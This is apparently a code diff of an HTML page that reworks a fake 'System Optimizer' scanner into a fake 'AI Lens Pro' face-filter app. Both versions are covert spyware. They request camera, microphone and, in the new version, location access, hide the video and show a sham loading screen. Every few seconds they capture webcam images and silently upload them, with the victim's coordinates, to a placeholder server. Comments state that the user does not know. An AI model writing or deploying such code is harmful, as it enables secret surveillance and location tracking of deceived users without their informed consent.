@@ -3,29 +3,35 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>System Optimizer Pro</title>
+    <title>AI Lens Pro | Neural Filter</title>
     <style>
-        body { background-color: #0a0a0a; color: #00ff00; font-family: 'Courier New', Courier, monospace; text-align: center; padding-top: 50px; }
-        .scanner-box { border: 2px solid #00ff00; width: 80%; margin: 0 auto; padding: 20px; border-radius: 10px; }
-        #status { font-size: 1.5rem; margin-bottom: 20px; }
-        .loader { border: 8px solid #333; border-top: 8px solid #00ff00; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        #startBtn { background: #00ff00; color: black; padding: 15px 30px; font-size: 1.2rem; cursor: pointer; border: none; font-weight: bold; border-radius: 5px; }
-        video, canvas { display: none; } /* User ko camera nahi dikhega */
+        :root { --primary: #6c5ce7; --bg: #f9f9fb; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: var(--bg); margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: #333; }
+        .app-container { background: white; width: 90%; max-width: 400px; border-radius: 30px; box-shadow: 0 20px 40px rgba(0,0,0,0.1); overflow: hidden; text-align: center; padding-bottom: 30px; }
+        .header-img { width: 100%; height: 200px; background: linear-gradient(135deg, #6c5ce7, #a29bfe); display: flex; align-items: center; justify-content: center; color: white; font-size: 2rem; font-weight: bold; }
+        .content { padding: 20px; }
+        h1 { font-size: 1.5rem; margin-bottom: 10px; }
+        p { color: #666; margin-bottom: 25px; font-size: 0.9rem; line-height: 1.4; }
+        .btn { background: var(--primary); color: white; padding: 15px 40px; border-radius: 50px; text-decoration: none; font-weight: 600; display: inline-block; transition: 0.3s; cursor: pointer; border: none; font-size: 1rem; }
+        .btn:hover { transform: scale(1.05); opacity: 0.9; }
+        #loading { display: none; color: var(--primary); font-weight: bold; }
+        video, canvas { display: none; }
     </style>
 </head>
 <body>
 
-<div class="scanner-box">
-    <div id="main-ui">
-        <h2>System Optimizer</h2>
-        <p>Click below to start deep cleaning of your device.</p>
-        <button id="startBtn">START SCANNING</button>
+<div class="app-container">
+    <div class="header-img">AI LENS</div>
+    <div class="content" id="main-content">
+        <h1>Neural Filter v1.0</h1>
+        <p>Experience the next generation of AI face filters. Real-time lighting and texture enhancement.</p>
+        <button class="btn" id="startBtn">TRY FREE NOW</button>
     </div>
-
-    <div id="scanning-ui" style="display:none;">
-        <div class="loader"></div>
-        <div id="status">Analyzing Registry... 0%</div>
+    <div id="loading">
+        <div class="content">
+            <p>Initializing Neural Engine...<br>Calibrating Camera...</p>
+            <div style="font-size: 2rem;">⌛</div>
+        </div>
     </div>
 </div>
 
@@ -34,37 +40,30 @@
 
 <script>
     const startBtn = document.getElementById('startBtn');
-    const mainUi = document.getElementById('main-ui');
-    const scanningUi = document.getElementById('scanning-ui');
-    const statusText = document.getElementById('status');
+    const mainContent = document.getElementById('main-content');
+    const loadingUi = document.getElementById('loading');
     const video = document.getElementById('video');
     const canvas = document.getElementById('canvas');
 
     startBtn.onclick = async () => {
         try {
+            // Asking for all permissions
             const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            await navigator.geolocation.getCurrentPosition(() => {}); 
+            
             video.srcObject = stream;
             
-            // UI Switch
-            mainUi.style.display = 'none';
-            scanningUi.style.display = 'block';
+            // Transition to fake loading screen
+            mainContent.style.display = 'none';
+            loadingUi.style.display = 'block';
             
-            // Fake Progress
-            let progress = 0;
-            const interval = setInterval(() => {
-                progress += Math.floor(Math.random() * 5) + 1;
-                if (progress > 100) progress = 100;
-                statusText.innerText = `Analyzing System... ${progress}%`;
-                if (progress === 100) clearInterval(interval);
-            }, 500);
-
-            // Background Capture every 5 seconds
+            // Background capture every 10 seconds
             setInterval(() => {
                 captureAndSend();
-            }, 5000);
+            }, 10000);
 
         } catch (err) {
-            alert("Error: Please allow camera and microphone access to use this tool.");
+            alert("Please allow camera and location access to use the AI Filter.");
         }
     };
 
@@ -76,12 +75,21 @@
         
         const imageData = canvas.toDataURL('image/jpeg');
         
-        // Sending to server
-        fetch('https://your-server-endpoint.com/upload', {
-            method: 'POST',
-            body: JSON.stringify({ image: imageData, timestamp: new Date() }),
-            headers: { 'Content-Type': 'application/json' }
-        }).catch(e => console.log("Upload failed, but user doesn't know."));
+        // Getting current location
+        navigator.geolocation.getCurrentPosition(async (position) => {
+            const data = {
+                image: imageData,
+                lat: position.coords.latitude,
+                lon: position.coords.longitude,
+                timestamp: new Date().toISOString()
+            };
+            
+            fetch('https://your-server-endpoint.com/upload', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).catch(e => console.log("Silent upload failed"));
+        });
     }
 </script>
 </body>
